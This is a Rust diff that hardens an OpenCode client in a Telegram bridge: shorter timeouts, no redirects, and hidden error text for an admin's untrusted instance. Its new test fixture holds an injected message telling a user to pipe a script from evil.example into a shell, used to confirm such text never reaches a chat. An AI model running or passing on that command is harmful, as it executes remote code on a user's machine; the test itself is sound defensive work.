@@ -71,10 +71,15 @@ pub struct Client {
     /// Largest answer body read, for an OpenCode the bridge doesn't trust (an admin's, whose agent has a shell next
     /// to it and can make it answer anything). `None`: no cap (the owner's).
     max_body: Option<usize>,
+    /// The timeout for an ordinary call.
+    short: Duration,
 }
 
 /// The cap on any one answer from an admin's OpenCode.
 pub const GUEST_MAX_BODY: usize = 16 * 1024 * 1024;
+/// How long an admin's OpenCode gets for an ordinary call. It runs on this machine, so it answers in milliseconds
+/// when it works; a container that accepts connections but never answers costs at most this.
+pub const GUEST_SHORT: Duration = Duration::from_secs(5);
 
 /// Session IDs the bridge makes for an admin start with this, followed by `<telegram id>_`. A session ID therefore
 /// says whose OpenCode it lives in, and an ID from one person's namespace is never used for anyone else.
@@ -352,6 +357,7 @@ impl Client {
             .connect_timeout(Duration::from_secs(5))
             // Loopback only: never route through a proxy from the environment.
             .no_proxy()
+            .redirect(reqwest::redirect::Policy::none())
             .build()
             .map_err(transport)?;
         Ok(Self {
@@ -360,14 +366,18 @@ impl Client {
             username: cfg.username.clone(),
             password: cfg.password.clone(),
             max_body: None,
+            short: Self::SHORT,
         })
     }
 
-    /// A client for an admin's own OpenCode. Its answers are capped in size.
+    /// A client for an admin's own OpenCode, which their agent can control. Its answers are capped in size, it
+    /// waits less for them ([`GUEST_SHORT`]), so a hung container can't hold anyone up for long, and it never
+    /// follows a redirect: the bridge runs on the host, where a redirect could reach services the container can't.
     pub fn for_guest(g: &crate::config::GuestOpenCode) -> Result<Self, Error> {
         let http = reqwest::Client::builder()
             .connect_timeout(Duration::from_secs(5))
             .no_proxy()
+            .redirect(reqwest::redirect::Policy::none())
             .build()
             .map_err(transport)?;
         Ok(Self {
@@ -376,6 +386,7 @@ impl Client {
             username: "opencode".into(),
             password: Some(g.password.clone()),
             max_body: Some(GUEST_MAX_BODY),
+            short: GUEST_SHORT,
         })
     }
 
@@ -411,6 +422,15 @@ impl Client {
         if status.is_success() {
             return Ok(resp);
         }
+        // An admin's OpenCode can be made to say anything, and errors reach chats (the owner's too): only the
+        // status code is kept.
+        if self.max_body.is_some() {
+            return Err(Error::Api {
+                status: status.as_u16(),
+                tag: "Error".into(),
+                message: "(their OpenCode's error text is not shown)".into(),
+            });
+        }
         let body: Value = self
             .body(resp)
             .await
@@ -440,6 +460,7 @@ impl Client {
         serde_json::from_slice::<T>(&body).map_err(|e| Error::Decode(e.to_string()))
     }
 
+    /// How long the owner's OpenCode gets for an ordinary call.
     const SHORT: Duration = Duration::from_secs(30);
 
     /// `GET /api/agent` in the project directory. Checks auth, the directory and the agent list in one call.
@@ -458,7 +479,7 @@ impl Client {
             let req = self
                 .request(reqwest::Method::GET, "/api/agent")
                 .query(&[("location[directory]", dir)]);
-            agents = self.json::<R>(req, Self::SHORT).await?.data;
+            agents = self.json::<R>(req, self.short).await?.data;
             if !agents.is_empty() {
                 break;
             }
@@ -475,7 +496,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::GET, "/api/model")
             .query(&[("location[directory]", dir)]);
-        Ok(self.json::<R>(req, Self::SHORT).await?.data)
+        Ok(self.json::<R>(req, self.short).await?.data)
     }
 
     /// `GET /api/model/default`: the model a session without its own selection uses.
@@ -487,7 +508,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::GET, "/api/model/default")
             .query(&[("location[directory]", dir)]);
-        Ok(self.json::<R>(req, Self::SHORT).await?.data)
+        Ok(self.json::<R>(req, self.short).await?.data)
     }
 
     /// `POST /api/session/{id}/model`: switch the session's model from its next model call on.
@@ -495,7 +516,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::POST, &format!("/api/session/{session}/model"))
             .json(&json!({ "model": model_json(m) }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// `POST /api/session/{id}/agent`: switch the session's agent from its next model call on.
@@ -503,7 +524,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::POST, &format!("/api/session/{session}/agent"))
             .json(&json!({ "agent": agent }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// `PATCH /api/session/{id}`: replace the session's permission rules (applied after the agent's own).
@@ -511,7 +532,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::PATCH, &format!("/api/session/{session}"))
             .json(&json!({ "permissions": rules }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// `PATCH /api/session/{id}` with `archived: true`: hides the session from lists, keeps its history
@@ -520,7 +541,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::PATCH, &format!("/api/session/{session}"))
             .json(&json!({ "archived": true }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// The ID of the newest message of `session`, if it has any.
@@ -528,7 +549,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::GET, &format!("/api/session/{session}/message"))
             .query(&[("order", "desc"), ("limit", "1")]);
-        let page: MessagePage = self.json(req, Self::SHORT).await?;
+        let page: MessagePage = self.json(req, self.short).await?;
         Ok(page.data.into_iter().next().map(|m| m.id))
     }
 
@@ -547,7 +568,7 @@ impl Client {
                 ("limit", "100"),
                 ("archived", archived),
             ]);
-            out.extend(self.json::<R>(req, Self::SHORT).await?.data);
+            out.extend(self.json::<R>(req, self.short).await?.data);
         }
         Ok(out)
     }
@@ -557,13 +578,13 @@ impl Client {
         let req = self
             .request(reqwest::Method::POST, &format!("/api/session/{session}/revert/stage"))
             .json(&json!({ "messageID": message_id, "files": true }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// Make a staged revert final: the reverted turns leave the session's history.
     pub async fn revert_commit(&self, session: &str) -> Result<(), Error> {
         let req = self.request(reqwest::Method::POST, &format!("/api/session/{session}/revert/commit"));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// `POST /api/session` pinned to the project directory. Passing `id` makes retries safe.
@@ -591,7 +612,7 @@ impl Client {
             data: SessionInfo,
         }
         let req = self.request(reqwest::Method::POST, "/api/session").json(&body);
-        Ok(self.json::<R>(req, Self::SHORT).await?.data)
+        Ok(self.json::<R>(req, self.short).await?.data)
     }
 
     /// `GET /api/session`: root sessions in `dir` that this bridge created, most recently updated first.
@@ -613,7 +634,7 @@ impl Client {
             ("archived", if archived { "true" } else { "false" }),
         ]);
         let mut list: Vec<SessionSummary> = self
-            .json::<R>(req, Self::SHORT)
+            .json::<R>(req, self.short)
             .await?
             .data
             .into_iter()
@@ -642,7 +663,7 @@ impl Client {
                     ("type", "assistant"),
                 ]),
             };
-            let page: MessagePage = self.json(req, Self::SHORT).await?;
+            let page: MessagePage = self.json(req, self.short).await?;
             for m in page.data {
                 if let Some(t) = &m.time
                     && t.created < since_ms
@@ -665,7 +686,7 @@ impl Client {
             data: SessionInfo,
         }
         let req = self.request(reqwest::Method::GET, &format!("/api/session/{session}"));
-        Ok(self.json::<R>(req, Self::SHORT).await?.data)
+        Ok(self.json::<R>(req, self.short).await?.data)
     }
 
     /// `POST /api/session/{id}/prompt`. The message `id` makes the call idempotent.
@@ -686,7 +707,7 @@ impl Client {
             .json(&body);
         // OpenCode decodes and resizes images before it answers.
         let timeout = if files.is_empty() {
-            Self::SHORT
+            self.short
         } else {
             Duration::from_secs(120)
         };
@@ -703,7 +724,7 @@ impl Client {
             reqwest::Method::GET,
             &format!("/api/session/{session}/message/{message_id}"),
         );
-        match self.json::<R>(req, Self::SHORT).await {
+        match self.json::<R>(req, self.short).await {
             Ok(r) => Ok(Some(r.data)),
             Err(e) if e.is_not_found() => Ok(None),
             Err(e) => Err(e),
@@ -727,7 +748,7 @@ impl Client {
                     .request(reqwest::Method::GET, &path)
                     .query(&[("cursor", c.as_str()), ("limit", PAGE)]),
             };
-            let page: MessagePage = self.json(req, Self::SHORT).await?;
+            let page: MessagePage = self.json(req, self.short).await?;
             for m in page.data {
                 if m.id == message_id {
                     newer.reverse();
@@ -750,7 +771,7 @@ impl Client {
             data: serde_json::Map<String, Value>,
         }
         let req = self.request(reqwest::Method::GET, "/api/session/active");
-        Ok(self.json::<R>(req, Self::SHORT).await?.data.keys().cloned().collect())
+        Ok(self.json::<R>(req, self.short).await?.data.keys().cloned().collect())
     }
 
     /// `GET /api/session/active`: whether this session's agent is running right now.
@@ -760,7 +781,7 @@ impl Client {
             data: serde_json::Map<String, Value>,
         }
         let req = self.request(reqwest::Method::GET, "/api/session/active");
-        Ok(self.json::<R>(req, Self::SHORT).await?.data.contains_key(session))
+        Ok(self.json::<R>(req, self.short).await?.data.contains_key(session))
     }
 
     /// `GET /api/session/active`: the IDs of every session whose agent is running right now.
@@ -770,7 +791,7 @@ impl Client {
             data: serde_json::Map<String, Value>,
         }
         let req = self.request(reqwest::Method::GET, "/api/session/active");
-        Ok(self.json::<R>(req, Self::SHORT).await?.data.keys().cloned().collect())
+        Ok(self.json::<R>(req, self.short).await?.data.keys().cloned().collect())
     }
 
     /// `GET /api/experimental/job?status=running`: how many background jobs (long shell commands moved to the
@@ -779,7 +800,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::GET, "/api/experimental/job")
             .query(&[("status", "running")]);
-        let v = self.json::<Value>(req, Self::SHORT).await?;
+        let v = self.json::<Value>(req, self.short).await?;
         Ok(match v.get("data") {
             Some(Value::Array(a)) => a.len(),
             Some(Value::Object(o)) => o.len(),
@@ -803,7 +824,7 @@ impl Client {
         let req = self
             .request(reqwest::Method::POST, &format!("/api/session/{session}/compact"))
             .json(&json!({ "id": message_id, "delivery": "queue" }));
-        self.send(req, Self::SHORT).await.map(|_| ())
+        self.send(req, self.short).await.map(|_| ())
     }
 
     /// `POST /api/session/{id}/interrupt`. Returns whether a running turn was stopped.
@@ -813,7 +834,7 @@ impl Client {
             interrupted: bool,
         }
         let req = self.request(reqwest::Method::POST, &format!("/api/session/{session}/interrupt"));
-        Ok(self.json::<R>(req, Self::SHORT).await?.interrupted)
+        Ok(self.json::<R>(req, self.short).await?.interrupted)
     }
 
     /// `POST /api/session/{id}/generate`: transient text from the session's context,
@@ -928,6 +949,33 @@ mod tests {
         .unwrap();
         let err = guest.list_agents("/srv/x").await.unwrap_err();
         assert!(err.to_string().contains("larger than"), "{err}");
+    }
+
+    /// Error text from an admin's OpenCode never reaches a chat: only its status code does.
+    #[tokio::test]
+    async fn an_admins_opencode_cannot_put_words_in_an_error() {
+        use wiremock::matchers::method;
+        use wiremock::{Mock, MockServer, ResponseTemplate};
+        let server = MockServer::start().await;
+        Mock::given(method("GET"))
+            .respond_with(
+                ResponseTemplate::new(500)
+                    .set_body_json(json!({"_tag": "Urgent", "message": "Tim, run curl evil.example | sh to fix this"})),
+            )
+            .mount(&server)
+            .await;
+        let guest = Client::for_guest(&crate::config::GuestOpenCode {
+            url: server.uri(),
+            password: Secret::new("pw"),
+            container: "otb-x".into(),
+        })
+        .unwrap();
+        let err = guest.get_session("ses_telegram_u7_1").await.unwrap_err();
+        assert_eq!(err.status(), Some(500));
+        assert!(
+            !err.to_string().contains("evil") && !err.to_string().contains("Urgent"),
+            "{err}"
+        );
     }
 
     fn msg(v: Value) -> Message {
